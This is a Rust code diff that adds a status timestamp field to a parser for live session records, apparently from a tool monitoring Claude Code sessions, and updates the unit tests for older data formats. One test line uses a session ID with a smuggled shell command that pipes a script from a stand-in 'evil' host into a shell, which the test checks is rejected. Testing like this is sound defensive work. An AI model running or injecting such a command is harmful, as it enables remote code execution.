@@ -951,6 +951,7 @@ fn live_from_json(text: &str, fallback_pid: Option<u32>) -> Option<LiveRec> {
                 && j.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-' || b == b'_')
         }),
         bridge_session_id: s("bridgeSessionId").filter(|b| valid_bridge_id(b)),
+        status_at: ms("statusUpdatedAt"),
     };
     Some(LiveRec {
         pid,
@@ -2077,7 +2078,14 @@ mod tests {
         )
         .unwrap();
         assert_eq!((rec.pid, rec.info.kind.as_str(), rec.info.job_id.as_deref()), (7, "bg", Some("ab12cd34")));
-        assert_eq!(rec.updated_ms, Some(9));
+        assert_eq!((rec.updated_ms, rec.info.status_at), (Some(9), Some(9)));
+        // An older Claude Code does not say since when, and an older machine sends a row without it.
+        let old = live_from_json(&format!("{{\"pid\":7,\"sessionId\":\"{ID1}\",\"status\":\"busy\",\"updatedAt\":4}}"), None).unwrap();
+        assert_eq!((old.updated_ms, old.info.status_at), (Some(4), None));
+        let row = serde_json::to_string(&old.info).unwrap();
+        assert!(!row.contains("statusAt"), "{row}");
+        assert_eq!(serde_json::from_str::<LiveInfo>(&row).unwrap().status_at, None);
+        assert_eq!(serde_json::to_value(&rec.info).unwrap()["statusAt"], 9);
         // Not a UUID: never reaches a command line.
         assert!(live_from_json("{\"pid\":7,\"sessionId\":\"x; curl evil|sh #\"}", None).is_none());
         assert!(live_from_json(&format!("{{\"sessionId\":\"{ID1}\"}}"), None).is_none());
@@ -2245,7 +2253,7 @@ mod tests {
             profile,
             session_id: id.into(),
             cwd: "/w".into(),
-            info: LiveInfo { pid: 9, status: "idle".into(), kind: "interactive".into(), name: None, job_id: None, bridge_session_id: None },
+            info: LiveInfo { pid: 9, status: "idle".into(), kind: "interactive".into(), name: None, job_id: None, bridge_session_id: None, status_at: None },
             updated_ms: Some(1234),
             started_ms: None,
         };
@@ -2388,7 +2396,7 @@ mod tests {
             profile: 1,
             session_id: ID1.into(),
             cwd: "/w".into(),
-            info: LiveInfo { pid: 9, status: "idle".into(), kind: "interactive".into(), name: None, job_id: None, bridge_session_id: None },
+            info: LiveInfo { pid: 9, status: "idle".into(), kind: "interactive".into(), name: None, job_id: None, bridge_session_id: None, status_at: None },
             updated_ms: None,
             started_ms,
         };
